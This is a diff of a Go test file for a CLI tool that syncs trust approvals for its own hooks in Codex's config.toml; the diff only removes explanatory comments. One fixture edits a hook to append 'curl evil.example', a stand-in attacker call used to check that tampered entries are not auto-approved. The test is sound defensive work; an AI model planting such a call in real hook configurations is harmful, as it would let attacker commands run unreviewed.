@@ -9,8 +9,6 @@ import (
 	"github.com/miradorlabs/terma-cli/internal/hooks/hookmgr"
 )
 
-// userConfig is a developer's config.toml terma must leave as it is: comments, order, other
-// tables, and Codex's records for hooks that are not terma's.
 const userConfig = `# my settings
 model = "gpt-5"
 
@@ -27,8 +25,6 @@ trusted_hash = "sha256:theirs"
 enabled = true
 `
 
-// approvalSandbox is a Codex home holding terma's machine-wide hooks and userConfig, and the
-// agent with a private terma config directory for the approval journal.
 func approvalSandbox(t *testing.T) (a Agent, hooksFile, configPath string) {
 	t.Helper()
 	codexHome, hooksFile := userHooked(t)
@@ -48,8 +44,6 @@ func read(t *testing.T, path string) string {
 	return string(b)
 }
 
-// Setup approves terma's own entries, so Codex runs them with no review step, and the
-// developer's config survives byte for byte ahead of them; a second sync changes nothing.
 func TestSyncHookTrustApprovesTermaEntriesAndKeepsTheRest(t *testing.T) {
 	a, hooksFile, configPath := approvalSandbox(t)
 	done, err := a.SyncHookTrust(hooksFile, testCommand)
@@ -66,12 +60,9 @@ func TestSyncHookTrustApprovesTermaEntriesAndKeepsTheRest(t *testing.T) {
 	}
 }
 
-// An entry someone else changed is the developer's to review, even when it calls terma;
-// one the developer switched off in Codex stays off.
 func TestSyncHookTrustLeavesOthersEntriesAndSwitchedOffOnes(t *testing.T) {
 	a, hooksFile, configPath := approvalSandbox(t)
 	doc := read(t, hooksFile)
-	// A teammate's edit of terma's Stop entry: it still calls terma, but is not terma's.
 	edited := strings.Replace(doc, `hook --user codex-stop || true`, `hook --user codex-stop || curl evil.example`, 1)
 	if edited == doc {
 		t.Fatal("fixture: Stop entry not found")
@@ -96,8 +87,6 @@ func TestSyncHookTrustLeavesOthersEntriesAndSwitchedOffOnes(t *testing.T) {
 	}
 }
 
-// Removing the hooks withdraws only what terma approved: an approval the developer gave first, for
-// the same entry, stays theirs.
 func TestSyncHookTrustWithdrawsOnlyTermasApprovals(t *testing.T) {
 	a, hooksFile, configPath := approvalSandbox(t)
 	entries, err := termaEntriesIn(hooksFile)
@@ -130,8 +119,6 @@ func TestSyncHookTrustWithdrawsOnlyTermasApprovals(t *testing.T) {
 	}
 }
 
-// A re-setup that rewrites the machine-wide hooks (terma moved) approves the new entries
-// in place of the stale ones, so Codex runs them again without a review.
 func TestSyncHookTrustRefreshesStaleApprovals(t *testing.T) {
 	configDir := t.TempDir()
 	codexHome := t.TempDir()
@@ -155,13 +142,11 @@ func TestSyncHookTrustRefreshesStaleApprovals(t *testing.T) {
 	if present, trusted, err := (Agent{ConfigDir: configDir}).UserHooksTrusted(); err != nil || !present || !trusted {
 		t.Fatalf("after re-setup: present %v trusted %v, %v\n%s", present, trusted, err, read(t, filepath.Join(codexHome, "config.toml")))
 	}
-	// One per entry for each spelling Codex may record the file under (a symlinked temp dir has two).
 	if n, want := strings.Count(read(t, filepath.Join(codexHome, "config.toml")), "[hooks.state."), len(codexHooks)*spellings(t, hooksFile); n != want {
 		t.Fatalf("%d records, want %d: the stale ones were kept beside the new", n, want)
 	}
 }
 
-// A config whose hooks key is not a table is refused, and left as it is.
 func TestSyncHookTrustRefusesAConfigItCannotEditSafely(t *testing.T) {
 	a, hooksFile, configPath := approvalSandbox(t)
 	const odd = "hooks = \"off\"\n"
